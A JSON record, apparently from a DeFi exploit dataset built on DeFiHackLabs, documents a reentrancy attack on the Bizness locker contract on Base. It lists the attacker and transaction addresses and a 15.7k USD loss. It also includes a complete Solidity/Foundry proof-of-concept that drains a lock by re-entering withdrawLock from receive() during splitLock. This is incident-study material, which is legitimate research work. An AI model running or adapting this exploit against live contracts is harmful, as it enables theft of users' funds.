@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20241201_bizness",
+  "slug": "bizness_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Bizness",
+  "attack_date": "2024-12-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:basescan.org/address/0xd6a7cfa86a41b8f40b8dfeb987582a479eb10693#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport '../interface.sol';\n\n// @KeyInfo - Total Lost : 15.7k USD\n// Attacker : https://basescan.org/address/0x3cc1edd8a25c912fcb51d7e61893e737c48cd98d\n// Attack Contract : https://basescan.org/address/0x0f30ae8f41a5d3cc96abd07adf1550a9a0e557b5\n// Vulnerable Contract : https://basescan.org/address/0xd6a7cfa86a41b8f40b8dfeb987582a479eb10693\n// Attack Tx : https://basescan.org/tx/0x984cb29cdb4e92e5899e9c94768f8a34047d0e1074f9c4109364e3682e488873\n\n// @Info\n// Vulnerable Contract Code : https://basescan.org/address/0xd6a7cfa86a41b8f40b8dfeb987582a479eb10693#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1872857132363645205\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant LOCKER = 0x80b9C9C883e376c4aA43d72413aB1Bd6A64A0654;\naddress constant BIZNESS_TOKEN = 0xF3a605573B93Fd22496f471A88AE45F35C1df5A7;\naddress constant ATTACKER = 0x0F30AE8f41a5d3Cc96abd07Adf1550A9A0E557b5;\n\ncontract Bizness is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 24282214 - 1;\n    uint256 lockId = 11;\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", blocknumToForkFrom);\n        fundingToken = BIZNESS_TOKEN;\n        vm.deal(address(this), 1 ether);\n        console.log(\"hello\");\n\n        vm.prank(ATTACKER);\n        ILocker(LOCKER).transferLock(lockId, address(this));\n    }\n\n    function testExploit() public balanceLog {\n        ILocker locker = ILocker(LOCKER);\n\n        Lock memory lockBefore = locker.locks(lockId);\n        console.log(\"lockBefore.amount \", lockBefore.amount);\n        // Step 1: Split the lock to trigger reentrancy\n        uint256 newSplitId = locker.splitLock{value: 0.011 ether}(lockId, lockBefore.amount - 1, 1735353747);\n\n        // EXPLOIT RESULT: \n        // - Original lock (lockId) is now withdrawn (empty)\n        // - New lock (newSplitId) contains (lockBefore.amount - 1) tokens\n        // - Contract balance increased by lockBefore.amount tokens\n        Lock memory lockAfter = locker.locks(newSplitId);\n        console.log(\"lockAfter.amount \", lockAfter.amount);\n    }\n    \n    function withdrawLock(uint256 _splitId) public {\n        // Step 3: withdraw full locked amount\n        ILocker locker = ILocker(LOCKER);\n        locker.withdrawLock(_splitId);\n    }\n\n    receive() external payable {\n        // Step 2: Reentrancy entry point\n        console.log('received 0.001 ether', msg.value);\n        withdrawLock(lockId);\n    }\n}\n\nstruct Lock {\n    address token;\n    uint256 tokenId;\n    address beneficiary;\n    uint256 amount;\n    uint256 unlockTime;\n    bool withdrawn;\n}\n\ninterface ILocker {\n    function locks(uint256 lockId) external view returns (Lock memory);\n    function splitLock(uint256 _id, uint256 _newAmount, uint256 _newUnlockTime) external payable returns (uint256 _splitId);\n    function withdrawLock(uint256 _id) external;\n    function transferLock(uint256 _id, address _newBeneficiary) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-12/Bizness_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1872857132363645205"
+    ]
+  }
+}
